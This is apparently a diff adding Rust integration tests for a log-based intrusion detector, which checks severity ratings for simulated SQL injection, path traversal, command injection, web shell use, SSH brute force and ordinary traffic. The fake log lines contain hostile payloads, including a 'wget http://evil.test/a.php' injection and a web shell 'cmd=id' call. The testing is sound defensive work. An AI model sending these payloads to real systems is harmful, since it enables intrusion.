@@ -1,0 +1,433 @@
+//! Whole attacks and ordinary days, from log lines to levels.
+#![expect(clippy::unwrap_used)]
+
+use awas::detect::Detector;
+use awas::engine::{Engine, Incident, Level};
+use awas::net::Allowlist;
+use awas::parse::{Format, parse_line};
+use awas::rules::Rules;
+use chrono::DateTime;
+
+const START: i64 = 1_797_476_400;
+
+fn run(lines: &[String]) -> Vec<Incident> {
+    run_with(lines, &[])
+}
+
+fn run_with(lines: &[String], allow: &[String]) -> Vec<Incident> {
+    let rules = Rules::load(None).unwrap();
+    let allow = Allowlist::new(allow).unwrap();
+    let mut detector = Detector::default();
+    let mut engine = Engine::new(60.0, 1, Vec::new());
+    let mut all = Vec::new();
+    for line in lines {
+        let record = parse_line(Format::Auto, line, START + 90 * 86_400);
+        let record = record.unwrap_or_else(|| panic!("not understood: {line}"));
+        for signal in detector.observe(&record, &rules, &allow, 24) {
+            all.extend(engine.apply(&signal, &rules));
+        }
+    }
+    all.extend(engine.into_ranked());
+    all
+}
+
+fn find<'a>(incidents: &'a [Incident], source: &str) -> &'a Incident {
+    incidents
+        .iter()
+        .find(|i| i.source == source)
+        .unwrap_or_else(|| panic!("no incident for {source}: {incidents:#?}"))
+}
+
+fn web(at: i64, ip: &str, request: &str, status: u16, bytes: u64, ua: &str) -> String {
+    let time = DateTime::from_timestamp(START + at, 0)
+        .unwrap()
+        .format("%d/%b/%Y:%H:%M:%S +0000");
+    format!(r#"{ip} - - [{time}] "{request} HTTP/1.1" {status} {bytes} "-" "{ua}""#)
+}
+
+fn auth(at: i64, program: &str, message: &str) -> String {
+    let time = DateTime::from_timestamp(START + at, 0)
+        .unwrap()
+        .format("%Y-%m-%dT%H:%M:%S%.6f+00:00");
+    format!("{time} web-1 {program}[77]: {message}")
+}
+
+fn failed(at: i64, ip: &str, user: &str) -> String {
+    auth(
+        at,
+        "sshd",
+        &format!("Failed password for {user} from {ip} port 4000 ssh2"),
+    )
+}
+
+const BROWSER: &str = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15";
+
+#[test]
+fn one_blocked_probe_is_low() {
+    let found = run(&[web(
+        0,
+        "198.51.100.1",
+        "GET /item?id=1%27%20or%201=1--",
+        404,
+        10,
+        BROWSER,
+    )]);
+    assert_eq!(find(&found, "198.51.100.1").level, Level::Low);
+}
+
+#[test]
+fn persistent_attacks_of_several_kinds_are_high_but_never_critical() {
+    let mut lines = Vec::new();
+    for i in 0..200 {
+        lines.push(web(
+            i,
+            "198.51.100.1",
+            "GET /item?id=1%27%20UNION%20SELECT%201--",
+            404,
+            10,
+            "sqlmap/1.7",
+        ));
+        lines.push(web(
+            i,
+            "198.51.100.1",
+            "GET /?f=../../../../etc/passwd",
+            404,
+            10,
+            "sqlmap/1.7",
+        ));
+        lines.push(web(
+            i,
+            "198.51.100.1",
+            "GET /?x=$(id)",
+            404,
+            10,
+            "sqlmap/1.7",
+        ));
+    }
+    let found = run(&lines);
+    let incident = find(&found, "198.51.100.1");
+    assert_eq!(incident.level, Level::High, "{incident:#?}");
+    assert_eq!(found.len(), 1);
+}
+
+#[test]
+fn slow_probes_fade() {
+    let hourly = |gap: i64| -> Vec<String> {
+        (0..6)
+            .map(|i| {
+                web(
+                    i * gap,
+                    "198.51.100.1",
+                    "GET /?q=1%27%20or%201=1--",
+                    404,
+                    1,
+                    BROWSER,
+                )
+            })
+            .collect()
+    };
+    let slow = find(&run(&hourly(6 * 3_600)), "198.51.100.1").score;
+    let fast = find(&run(&hourly(10)), "198.51.100.1").score;
+    assert!(slow < 10.0 && fast > 30.0, "slow {slow}, fast {fast}");
+}
+
+#[test]
+fn ssh_background_noise_is_medium_at_most() {
+    let lines: Vec<String> = (0..500)
+        .map(|i| {
+            failed(
+                i,
+                "198.51.100.7",
+                if i % 2 == 0 {
+                    "root"
+                } else {
+                    "invalid user admin"
+                },
+            )
+        })
+        .collect();
+    let found = run(&lines);
+    assert_eq!(find(&found, "198.51.100.7").level, Level::Medium);
+}
+
+#[test]
+fn login_after_failures_is_critical_and_followed() {
+    let mut lines: Vec<String> = (0..40)
+        .map(|i| failed(i, "198.51.100.7", "deploy"))
+        .collect();
+    lines.push(auth(
+        50,
+        "sshd",
+        "Accepted password for deploy from 198.51.100.7 port 4001 ssh2",
+    ));
+    let found = run(&lines);
+    let incident = find(&found, "198.51.100.7");
+    assert_eq!(
+        (incident.level, incident.evidence.len()),
+        (Level::Critical, 1)
+    );
+
+    lines.push(auth(
+        90,
+        "sudo",
+        "   deploy : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/sbin/useradd eve",
+    ));
+    lines.push(auth(
+        91,
+        "useradd",
+        "new user: name=eve, UID=1005, GID=1005, home=/home/eve, shell=/bin/bash, from=/dev/pts/0",
+    ));
+    let found = run(&lines);
+    let incident = find(&found, "198.51.100.7");
+    assert!(incident.score >= 95.0 && incident.rules.contains_key("host.post-compromise"));
+}
+
+#[test]
+fn people_who_mistype_or_use_keys_are_not_attackers() {
+    let mut lines: Vec<String> = (0..3).map(|i| failed(i, "198.51.100.8", "bob")).collect();
+    lines.push(auth(
+        9,
+        "sshd",
+        "Accepted password for bob from 198.51.100.8 port 1 ssh2",
+    ));
+    lines.extend((0..20).map(|i| failed(100 + i, "198.51.100.9", "carol")));
+    lines.push(auth(
+        130,
+        "sshd",
+        "Accepted publickey for carol from 198.51.100.9 port 1 ssh2: ED25519 SHA256:x",
+    ));
+    let found = run(&lines);
+    assert_eq!(find(&found, "198.51.100.8").level, Level::Low);
+    assert!(find(&found, "198.51.100.9").level < Level::Critical);
+}
+
+#[test]
+fn one_invalid_user_try_counts_once() {
+    let found = run(&[
+        auth(0, "sshd", "Invalid user hunter2 from 198.51.100.7 port 1"),
+        failed(1, "198.51.100.7", "invalid user hunter2"),
+        auth(
+            2,
+            "sshd",
+            "Connection closed by invalid user hunter2 198.51.100.7 port 1 [preauth]",
+        ),
+    ]);
+    let incident = find(&found, "198.51.100.7");
+    assert_eq!(incident.events, 1);
+    // It may be a password typed in the wrong field.
+    assert!(!serde_json::to_string(incident).unwrap().contains("hunter2"));
+}
+
+#[test]
+fn distributed_attack_is_found_by_account() {
+    let lines: Vec<String> = (0..30)
+        .map(|i| failed(i, &format!("198.51.100.{i}"), "root"))
+        .collect();
+    let found = run(&lines);
+    assert!(find(&found, "account:root").level >= Level::Medium);
+}
+
+#[test]
+fn exposed_file_is_high_unless_it_is_the_home_page() {
+    let exposed = run(&[web(0, "198.51.100.1", "GET /.env", 200, 812, BROWSER)]);
+    assert_eq!(find(&exposed, "198.51.100.1").level, Level::High);
+
+    // Single-page apps answer every address with the same page.
+    let app = run(&[
+        web(0, "203.0.113.50", "GET /", 200, 1500, BROWSER),
+        web(1, "198.51.100.1", "GET /.env", 200, 1500, BROWSER),
+        web(
+            2,
+            "198.51.100.1",
+            "GET /uploads/shell.php",
+            200,
+            1500,
+            BROWSER,
+        ),
+    ]);
+    assert_eq!(find(&app, "198.51.100.1").level, Level::Low);
+}
+
+#[test]
+fn web_shell_in_use_after_an_exploit_is_critical() {
+    let mut lines = vec![web(
+        0,
+        "198.51.100.1",
+        "POST /upload?x=;wget%20http://evil.test/a.php",
+        500,
+        10,
+        BROWSER,
+    )];
+    for i in 1..5 {
+        lines.push(web(
+            i,
+            "198.51.100.1",
+            "POST /uploads/a.php?cmd=id",
+            200,
+            90 + i as u64,
+            BROWSER,
+        ));
+    }
+    let found = run(&lines);
+    assert_eq!(find(&found, "198.51.100.1").level, Level::Critical);
+}
+
+#[test]
+fn web_login_brute_force() {
+    let mut lines: Vec<String> = (0..30)
+        .map(|i| web(i, "198.51.100.1", "POST /wp-login.php", 200, 4000, BROWSER))
+        .collect();
+    assert_eq!(find(&run(&lines), "198.51.100.1").level, Level::Medium);
+    lines.push(web(
+        40,
+        "198.51.100.1",
+        "POST /wp-login.php",
+        302,
+        0,
+        BROWSER,
+    ));
+    assert_eq!(find(&run(&lines), "198.51.100.1").level, Level::High);
+}
+
+#[test]
+fn ordinary_day_is_silent() {
+    let mut lines = Vec::new();
+    let pages = [
+        "/",
+        "/about",
+        "/search?q=student+union+select+committee",
+        "/blog/how-to-drop-a-table-in-sql",
+        "/api/orders?sort=price&order=desc&id=5",
+        "/assets/app.js?v=1.2.3",
+        "/login?next=/account",
+        "/products?filter[price]=10",
+        "/search?q=it%27s+10+or+20%25+off",
+        "/.well-known/security.txt",
+        "/docs/../docs/intro",
+        "/images/photo.jpg",
+        "/share?u=https://example.com/a?b=c",
+        "/search?q=O%27Reilly%20and%20sons",
+        "/api/data?fields=id,name&where=active",
+        "/users/5/sessions",
+        "/?utm_source=x&utm_campaign=sleep%20week",
+        "/search?q=rock+%26+roll+%7C+jazz",
+        "/wiki/Cat_(Unix)",
+        "/calendar?on=monday&load=1",
+    ];
+    for i in 0..400_i64 {
+        let page = pages[usize::try_from(i).unwrap() % pages.len()];
+        lines.push(web(
+            i,
+            &format!("203.0.113.{}", i % 40),
+            &format!("GET {page}"),
+            200,
+            900 + i as u64 * 100,
+            BROWSER,
+        ));
+    }
+    lines.push(web(
+        500,
+        "203.0.113.5",
+        "GET /favicon.ico",
+        404,
+        10,
+        BROWSER,
+    ));
+    lines.push(web(501, "203.0.113.5", "POST /login", 401, 10, BROWSER));
+    lines.push(web(505, "203.0.113.5", "POST /login", 302, 10, BROWSER));
+    lines.push(auth(
+        0,
+        "sshd",
+        "Accepted publickey for bob from 203.0.113.5 port 1 ssh2: ED25519 SHA256:x",
+    ));
+    lines.push(auth(
+        60,
+        "sudo",
+        "     bob : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/apt update",
+    ));
+    let found = run(&lines);
+    assert!(found.is_empty(), "{found:#?}");
+}
+
+#[test]
+fn learns_before_reporting_new_things() {
+    let login = |at: i64, ip: &str| {
+        auth(
+            at,
+            "sshd",
+            &format!("Accepted publickey for bob from {ip} port 1 ssh2: ED25519 SHA256:x"),
+        )
+    };
+    let day = 86_400;
+    let found = run(&[
+        login(0, "203.0.113.5"),
+        login(60, "203.0.113.6"),
+        login(2 * day, "203.0.113.6"),
+        login(3 * day, "203.0.113.7"),
+    ]);
+    assert_eq!(found.len(), 1);
+    assert!(
+        find(&found, "203.0.113.7")
+            .rules
+            .contains_key("ssh.new-address")
+    );
+}
+
+#[test]
+fn root_rights_for_a_new_user_are_critical() {
+    let found = run(&[auth(
+        0,
+        "useradd",
+        "new user: name=toor, UID=0, GID=0, home=/root, shell=/bin/bash, from=none",
+    )]);
+    assert_eq!(find(&found, "user:toor").level, Level::Critical);
+}
+
+#[test]
+fn allowlist_and_quiet_day() {
+    let probe = |at: i64| web(at, "198.51.100.1", "GET /?q=<script>", 404, 1, BROWSER);
+    assert!(run_with(&[probe(0)], &["198.51.100.0/24".into()]).is_empty());
+    let found = run(&[probe(0), probe(10), probe(3 * 86_400)]);
+    assert_eq!(found.len(), 2, "a quiet day ends an incident");
+}
+
+#[test]
+fn weak_evidence_cannot_hide_strong_evidence() {
+    let mut lines: Vec<String> = (0..30)
+        .map(|i| {
+            web(
+                i,
+                "198.51.100.7",
+                &format!("GET /{i}/.env"),
+                200,
+                5_000 + i as u64,
+                BROWSER,
+            )
+        })
+        .collect();
+    lines.extend((31..60).map(|i| failed(i, "198.51.100.7", "root")));
+    lines.push(auth(
+        61,
+        "sshd",
+        "Accepted password for root from 198.51.100.7 port 4001 ssh2",
+    ));
+    assert_eq!(find(&run(&lines), "198.51.100.7").level, Level::Critical);
+}
+
+#[test]
+fn advice_follows_the_evidence() {
+    let found = run(&[
+        web(0, "198.51.100.1", "GET /.env", 200, 812, BROWSER),
+        web(
+            1,
+            "198.51.100.1",
+            "GET /?x=;wget%20http://evil.test/a",
+            404,
+            10,
+            BROWSER,
+        ),
+    ]);
+    let rules = Rules::load(None).unwrap();
+    let main = awas::notify::main_rule(find(&found, "198.51.100.1"), &rules).unwrap();
+    assert_eq!(main.id, "web.sensitive-file");
+}
